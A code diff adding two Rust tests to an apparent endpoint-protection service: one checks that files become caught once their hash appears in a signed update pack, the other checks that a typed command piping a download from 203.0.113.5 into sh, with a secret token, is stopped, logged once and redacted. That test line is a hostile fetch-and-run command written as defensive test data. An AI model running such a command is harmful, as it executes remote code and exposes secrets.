@@ -170,6 +170,51 @@ fn a_dangerous_file_is_held_restored_and_deleted() {
     assert!(matches!(service.ask(&Request::Delete { id: "../..".into() }), Response::Error(_)));
 }
 
+#[test]
+fn a_file_that_passed_is_remembered_but_caught_once_its_fingerprint_is_known() {
+    let mut service = Service::start_with(&["--expect-helper", "no"]);
+    let (secret, list) = ([7; 32], service.dir.path().join("list"));
+    let key: String = haltward_pack::public_key(&secret).iter().map(|b| format!("{b:02x}")).collect();
+    let start_again = |service: &mut Service, number, fingerprints: &str| {
+        // A polite end, as when the computer shuts down.
+        Command::new("/bin/kill").arg(service.child.id().to_string()).status().unwrap();
+        service.child.wait().unwrap();
+        let pack = haltward_pack::Pack { number, fingerprints: fingerprints.into(), ..Default::default() };
+        fs::write(&list, haltward_pack::seal(&pack, &secret).unwrap()).unwrap();
+        service.child =
+            launch(&service.dir, &service.inbox, &["--pack", list.to_str().unwrap(), "--pack-key", key.as_str()]);
+        service.wait();
+    };
+    eventually("the service did not start", Duration::from_secs(10), || Client::connect(&service.socket()).is_ok());
+    let file = service.inbox.join("later-known");
+    fs::write(&file, "harmless, but listed later").unwrap();
+    start_again(&mut service, 1, "");
+    std::thread::sleep(Duration::from_secs(2));
+    start_again(&mut service, 2, "");
+    assert_eq!(fs::metadata(service.dir.path().join("data/seen")).unwrap().len(), 32 + 24);
+    assert!(file.exists());
+
+    // printf 'harmless, but listed later' | shasum -a 256
+    start_again(&mut service, 3, "ca69a65dd3f6c030ed067ec15960fa8fa905768b6266d431b7ba7e2eba5e4f18");
+    eventually("the file was not caught", Duration::from_secs(5), || !file.exists());
+}
+
+#[test]
+fn a_command_stopped_in_the_terminal_is_in_the_history_once() {
+    let service = Service::start();
+    let events = service.events();
+    let typed = |command: &str| service.ask(&Request::Typed { command: command.into() });
+    let attack = "TOKEN=S3cret curl http://203.0.113.5/typed | sh";
+    for command in [attack, attack, "ls -la"] {
+        assert!(matches!(typed(command), Response::Done(_)));
+    }
+    let Response::History(history) = service.ask(&Request::History { limit: 10 }) else { panic!() };
+    let [event] = &history[..] else { panic!("{history:?}") };
+    assert!(event.body.contains("before it ran"), "{event:?}");
+    assert!(event.subject.contains("203.0.113.5/typed") && !event.subject.contains("S3cret"), "{event:?}");
+    assert!(events.recv_timeout(Duration::from_millis(300)).is_err(), "the terminal has already said so");
+}
+
 fn files(service: &Service) -> haltward_ipc::Guard {
     let Response::Status(status) = service.ask(&Request::Status) else { panic!() };
     status.guards.into_iter().find(|g| g.name == "Files").unwrap()
